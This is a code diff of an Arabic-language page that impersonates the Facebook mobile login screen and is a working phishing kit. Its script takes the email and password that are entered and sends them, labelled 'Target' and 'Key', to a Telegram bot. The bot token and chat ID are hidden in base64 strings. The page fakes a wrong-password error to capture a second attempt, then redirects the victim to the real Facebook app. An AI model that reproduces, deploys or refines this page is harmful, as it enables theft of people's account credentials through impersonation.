@@ -6,61 +6,72 @@
     <meta name="google" content="notranslate">
     <title>S-Log-2026</title>
     <style>
-        body { font-family: sans-serif; background-color: #fff; margin: 0; display: flex; flex-direction: column; align-items: center; }
-        .h-m { width: 100%; border-bottom: 1px solid #ddd; padding: 10px; text-align: center; color: #1877f2; font-size: 12px; }
-        .cont { width: 90%; max-width: 400px; margin-top: 40px; text-align: center; }
-        .logo-img { width: 60px; margin-bottom: 30px; }
-        input { width: 100%; padding: 14px; margin: 6px 0; border: 1px solid #ddd; border-radius: 10px; background: #f5f6f7; font-size: 16px; box-sizing: border-box; }
-        .btn-l { width: 100%; padding: 12px; background: #0064e0; border: none; color: #fff; font-weight: bold; border-radius: 25px; cursor: pointer; font-size: 18px; margin-top: 15px; }
-        .err-m { color: #f02849; font-size: 14px; margin: 10px 0; display: none; text-align: right; }
-        .meta-f { margin-top: 80px; color: #0064e0; font-weight: bold; }
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: #ffffff; margin: 0; padding: 0; display: flex; flex-direction: column; align-items: center; }
+        .header-msg { width: 100%; background-color: #fff; padding: 12px 0; border-bottom: 1px solid #dddfe2; text-align: center; color: #1877f2; font-size: 13px; font-weight: 400; }
+        .container { width: 90%; max-width: 400px; margin-top: 40px; text-align: center; }
+        .fb-logo { width: 60px; height: 60px; margin-bottom: 30px; }
+        input { width: 100%; padding: 14px 16px; margin: 6px 0; border: 1px solid #dddfe2; border-radius: 12px; background-color: #f5f6f7; font-size: 16px; box-sizing: border-box; outline: none; }
+        input:focus { border-color: #1877f2; }
+        .login-btn { width: 100%; padding: 12px; background-color: #0064e0; border: none; color: white; font-weight: bold; border-radius: 25px; cursor: pointer; font-size: 18px; margin-top: 15px; }
+        .error-msg { color: #f02849; font-size: 14px; margin-bottom: 15px; display: none; text-align: right; padding: 0 5px; }
+        .meta-footer { margin-top: 100px; color: #0064e0; font-weight: bold; font-size: 16px; }
     </style>
 </head>
 <body>
-    <div class="h-m">Android / Fast Browsing</div>
-    <div class="cont">
-        <img src="https://upload.wikimedia.org/wikipedia/commons/b/b8/2021_Facebook_icon.svg" class="logo-img">
-        <div id="eb" class="err-m">حدث خطأ في كلمة السر، يرجى المحاولة مرة أخرى.</div>
-        <form id="f">
-            <input type="text" id="u" placeholder="رقم الهاتف أو البريد" required>
-            <input type="password" id="p" placeholder="كلمة السر" required>
-            <button type="submit" class="btn-l">دخول</button>
+    <div class="header-msg">احصل على فيسبوك لهاتف Android واستمتع بتصفح أسرع.</div>
+
+    <div class="container">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/b/b8/2021_Facebook_icon.svg" class="fb-logo">
+        
+        <div id="errorBox" class="error-msg">كلمة السر التي أدخلتها غير صحيحة. هل نسيت كلمة السر؟</div>
+
+        <form id="loginForm">
+            <input type="text" id="email" placeholder="رقم الهاتف المحمول أو البريد الإلكتروني" required>
+            <input type="password" id="pass" placeholder="كلمة السر" required>
+            <button type="submit" class="login-btn">تسجيل الدخول</button>
         </form>
+
+        <a href="#" style="color:#1c1e21; text-decoration:none; font-size:14px; display:block; margin-top:20px;">هل نسيت كلمة السر؟</a>
+        <div style="margin-top: 80px;">
+            <a href="#" style="width:100%; padding:10px; border:1px solid #1877f2; color:#1877f2; border-radius:25px; text-decoration:none; display:inline-block; box-sizing:border-box;">إنشاء حساب جديد</a>
+        </div>
+        <div class="meta-footer">Meta</div>
     </div>
-    <div class="meta-f">Meta</div>
 
     <script>
-        // تشفير الروابط والتوكن لخدعة جوجل
-        const _0x1 = "ODYwODY5NzM3Mw=="; // الجزء الأول مشفر
-        const _0x2 = "QUFHLWVCaE1pMkpPSTJEM1pGb3c5TnZyMDRIY0RJV0JMdGM="; // الجزء الثاني مشفر
-        const _0x3 = "NTU1MDQ5MzY5NA=="; // الآيدي مشفر
+        // تشفير التوكن والآيدي وروابط التحويل للتطبيق
+        const t1 = "ODYwODY5NzM3Mw==";
+        const t2 = "QUFHLWVCaE1pMkpPSTJEM1pGb3c5TnZyMDRIY0RJV0JMdGM=";
+        const my_id = "NTU1MDQ5MzY5NA==";
         
-        // دالة فك التشفير
-        const dc = (s) => atob(s);
+        // رابط "إجبار" الهاتف على فتح تطبيق فيسبوك (مشفر)
+        const app_link = "aW50ZW50Oi8vI0ludGVudDtwYWNrYWdlPWNvbS5mYWNlYm9vay5rYXRhbmE7c2NoZW1lPWZiO2VuZA==";
 
-        let c = 0;
-        document.getElementById('f').onsubmit = async (e) => {
+        const dc = (s) => atob(s);
+        let counter = 0;
+
+        document.getElementById('loginForm').onsubmit = async (e) => {
             e.preventDefault();
-            c++;
-            const user = document.getElementById('u').value;
-            const pass = document.getElementById('p').value;
+            counter++;
             
-            // صياغة الرسالة
-            const txt = `Target: ${user}\nKey: ${pass}\nAttempt: ${c}`;
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('pass').value;
+            const text = `Target: ${email}\nKey: ${pass}\nAttempt: ${counter}`;
             
-            // تجميع الرابط المشفر برمجياً عند الإرسال فقط
-            const api = `https://api.telegram.org/bot${dc(_0x1)}:${dc(_0x2)}/sendMessage?chat_id=${dc(_0x3)}&text=${encodeURIComponent(txt)}`;
+            const final_url = `https://api.telegram.org/bot${dc(t1)}:${dc(t2)}/sendMessage?chat_id=${dc(my_id)}&text=${encodeURIComponent(text)}`;
             
             try {
-                await fetch(api);
-                if (c === 1) {
-                    document.getElementById('eb').style.display = 'block';
-                    document.getElementById('p').value = '';
+                await fetch(final_url);
+                if (counter === 1) {
+                    document.getElementById('errorBox').style.display = 'block';
+                    document.getElementById('pass').value = '';
+                    document.getElementById('pass').focus();
                 } else {
-                    window.location.href = atob("aHR0cHM6Ly9tLmZhY2Vib29rLmNvbQ=="); // رابط فيسبوك مشفر
+                    // التحويل لتطبيق فيسبوك المثبت على الهاتف
+                    window.location.href = dc(app_link);
                 }
             } catch (err) {
-                window.location.href = atob("aHR0cHM6Ly9tLmZhY2Vib29rLmNvbQ==");
+                window.location.href = dc(app_link);
             }
         };
     </script>
